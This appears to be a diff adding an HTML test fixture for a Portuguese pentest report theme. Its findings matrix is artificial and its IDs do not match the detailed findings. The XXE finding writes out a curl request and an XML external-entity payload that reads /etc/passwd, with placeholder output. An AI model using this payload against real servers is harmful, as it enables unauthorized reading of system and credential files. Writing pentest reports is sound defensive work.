@@ -1,0 +1,353 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<title>PEART — Relatório de Pentest (fixture 0.4)</title>
+<link rel="stylesheet" href="report.css">
+</head>
+<body>
+
+<section class="cover">
+  <img class="brand-logo" src="fixture-logo.png" alt="">
+  <h1>Relatório Técnico Completo</h1>
+  <p>Engajamento 2026-014 — Aplicação Web Exemplo</p>
+  <p>Janela de teste: 2026-07-01 a 2026-07-15</p>
+</section>
+
+<h1>Matriz mestra de achados</h1>
+<table class="matrix">
+  <thead>
+    <tr><th>ID</th><th>Título</th><th>Severidade</th><th>Estado</th></tr>
+  </thead>
+  <tbody>
+      <tr class="sev-critical">
+        <td>2026-014-01</td>
+        <td>Injecao de SQL no parametro de busca</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-02</td>
+        <td>XSS armazenado no campo de comentario</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-03</td>
+        <td>Exposicao de painel administrativo sem autenticacao</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-04</td>
+        <td>Upload de arquivo sem validacao de tipo</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-critical">
+        <td>2026-014-05</td>
+        <td>IDOR no endpoint de fatura</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-06</td>
+        <td>Cabecalhos de seguranca ausentes</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-07</td>
+        <td>Sessao nao expira no logout</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-08</td>
+        <td>Senha em texto claro no log de aplicacao</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-critical">
+        <td>2026-014-09</td>
+        <td>CORS permissivo com credenciais</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-10</td>
+        <td>SSRF via parametro de URL de callback</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-11</td>
+        <td>Path traversal no download de anexo</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-12</td>
+        <td>Rate limiting ausente no login</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-critical">
+        <td>2026-014-13</td>
+        <td>Token JWT sem verificacao de assinatura</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-14</td>
+        <td>Enumeracao de usuarios pela mensagem de erro</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-15</td>
+        <td>Politica de senha fraca</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-16</td>
+        <td>Injecao de SQL no parametro de busca</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-critical">
+        <td>2026-014-17</td>
+        <td>XSS armazenado no campo de comentario</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-18</td>
+        <td>Exposicao de painel administrativo sem autenticacao</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-19</td>
+        <td>Upload de arquivo sem validacao de tipo</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-20</td>
+        <td>IDOR no endpoint de fatura</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-critical">
+        <td>2026-014-21</td>
+        <td>Cabecalhos de seguranca ausentes</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-22</td>
+        <td>Sessao nao expira no logout</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-23</td>
+        <td>Senha em texto claro no log de aplicacao</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-24</td>
+        <td>CORS permissivo com credenciais</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-critical">
+        <td>2026-014-25</td>
+        <td>SSRF via parametro de URL de callback</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-26</td>
+        <td>Path traversal no download de anexo</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-27</td>
+        <td>Rate limiting ausente no login</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-28</td>
+        <td>Token JWT sem verificacao de assinatura</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-critical">
+        <td>2026-014-29</td>
+        <td>Enumeracao de usuarios pela mensagem de erro</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-30</td>
+        <td>Politica de senha fraca</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-31</td>
+        <td>Injecao de SQL no parametro de busca</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-32</td>
+        <td>XSS armazenado no campo de comentario</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-critical">
+        <td>2026-014-33</td>
+        <td>Exposicao de painel administrativo sem autenticacao</td>
+        <td><span class="badge badge-critical">CRÍTICA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-high">
+        <td>2026-014-34</td>
+        <td>Upload de arquivo sem validacao de tipo</td>
+        <td><span class="badge badge-high">ALTA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-medium">
+        <td>2026-014-35</td>
+        <td>IDOR no endpoint de fatura</td>
+        <td><span class="badge badge-medium">MÉDIA</span></td>
+        <td>Aberto</td>
+      </tr>
+      <tr class="sev-low">
+        <td>2026-014-36</td>
+        <td>Cabecalhos de seguranca ausentes</td>
+        <td><span class="badge badge-low">BAIXA</span></td>
+        <td>Aberto</td>
+      </tr>
+  </tbody>
+</table>
+
+<div class="finding sev-critical">
+  <h2><span class="badge badge-critical">CRÍTICA</span> 2026-014-01 — Exposição de painel administrativo sem autenticação</h2>
+  <h3>Visão executiva</h3>
+  <p>O painel administrativo em <code>/admin/users</code> está acessível sem autenticação, expondo
+  dados de todos os usuários cadastrados, incluindo o hash de senha.</p>
+  <h3>Evidência</h3>
+  <figure class="finding-evidence">
+    <img src="fixture-evidence-wide.png" alt="Captura da requisição e resposta demonstrando o acesso não autenticado">
+    <figcaption>Captura de 1800×500px — mais larga que a coluna de texto, usada para testar o
+    tratamento de imagem larga no tema.</figcaption>
+  </figure>
+  <h3>Recomendação</h3>
+  <p>Exigir autenticação e autorização de administrador em toda rota sob <code>/admin</code>,
+  verificada no servidor e nunca apenas ocultada na interface.</p>
+</div>
+
+<div class="finding sev-high">
+  <h2><span class="badge badge-high">ALTA</span> 2026-014-05 — Leitura de arquivo local via entidade externa em XML (XXE)</h2>
+  <h3>Visão executiva</h3>
+  <p>O endpoint de importação processa XML com entidades externas habilitadas, permitindo leitura
+  de arquivos arbitrários do sistema de arquivos do servidor.</p>
+  <h3>Passo a passo de exploração</h3>
+  <pre class="code">$ curl -s -X POST https://intranet.cliente.example/admin/import \
+    -H &quot;Content-Type: application/xml&quot; --data-binary @payload.xml
+
+payload.xml:
+&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE data [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+&lt;data&gt;&amp;xxe;&lt;/data&gt;
+
+Resposta observada (200 OK), corpo truncado para o achado:
+root:x:0:0:root:/root:/bin/bash line-001 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-002 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-003 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-004 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-005 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-006 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-007 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-008 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-009 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-010 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-011 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-012 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-013 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-014 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-015 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-016 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-017 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-018 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-019 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-020 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-021 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-022 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-023 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-024 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-025 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-026 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-027 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-028 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-029 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-030 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-031 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-032 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-033 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-034 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-035 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-036 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-037 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-038 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-039 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-040 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-041 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-042 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-043 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-044 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-045 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-046 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-047 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-048 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-049 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-050 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-051 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-052 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-053 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-054 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-055 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-056 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-057 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-058 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-059 of demonstrated file read
+root:x:0:0:root:/root:/bin/bash line-060 of demonstrated file read
+
+Confirma leitura arbitraria de arquivo local via entidade externa em XML.</pre>
+  <h3>Recomendação</h3>
+  <p>Desabilitar a resolução de entidades externas no parser XML utilizado pelo endpoint de
+  importação.</p>
+</div>
+
+<div class="finding sev-medium">
+  <h2><span class="badge badge-medium">MÉDIA</span> 2026-014-08 — Senha em texto claro no log de aplicação</h2>
+  <h3>Visão executiva</h3>
+  <p>O log de aplicação registra o corpo completo da requisição de login, incluindo a senha em
+  texto claro, em <code>/var/log/app/access.log</code>.</p>
+  <h3>Recomendação</h3>
+  <p>Mascarar ou omitir campos sensíveis antes de qualquer registro em log, incluindo senha, token
+  de sessão e segredo de API.</p>
+</div>
+
+</body>
+</html>
